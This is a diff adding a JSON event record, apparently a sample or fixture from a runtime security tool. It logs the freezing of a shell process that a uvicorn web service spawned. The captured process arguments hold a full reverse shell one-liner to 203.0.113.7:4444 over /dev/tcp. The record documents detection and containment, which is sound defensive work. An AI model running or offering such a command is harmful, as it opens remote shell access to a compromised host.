@@ -1,0 +1,30 @@
+{
+  "v": 1,
+  "msg": "event",
+  "vm_id": "4c4c4544004d3510804bc4c04f565931",
+  "event": {
+    "event_id": "evt-4c4c4544-a3f9c2-103",
+    "incident_id": "inc-4c4c4544-a3f9c2-1",
+    "ts": "2026-12-03T12:00:01.181Z",
+    "mode": "live",
+    "workload_id": "4c4c4544004d3510804bc4c04f565931",
+    "type": "contained",
+    "data": {
+      "action": "Process frozen",
+      "target": "pid 4242 (sh)",
+      "trace": {
+        "process_tree": [
+          { "pid": 1873, "ppid": 1, "comm": "python3", "exe": "/usr/bin/python3.12", "argv": ["python3", "-m", "uvicorn", "app:app", "--port", "8000"], "uid": 33, "unit": "demo-api.service" },
+          { "pid": 4242, "ppid": 1873, "comm": "sh", "exe": "/usr/bin/dash", "argv": ["sh", "-c", "sh -i >& /dev/tcp/203.0.113.7/4444 0>&1"], "uid": 33, "unit": "demo-api.service" }
+        ],
+        "trigger": { "syscall": "connect", "ts": "2026-12-03T12:00:01.172Z", "pid": 4242, "detail": "AF_INET SOCK_STREAM 203.0.113.7:4444" },
+        "files": [],
+        "network": [],
+        "actions": [
+          { "action": "freeze", "target": "pid 4242 (sh)", "ok": true, "ts": "2026-12-03T12:00:01.179Z" }
+        ],
+        "truncated": false
+      }
+    }
+  }
+}
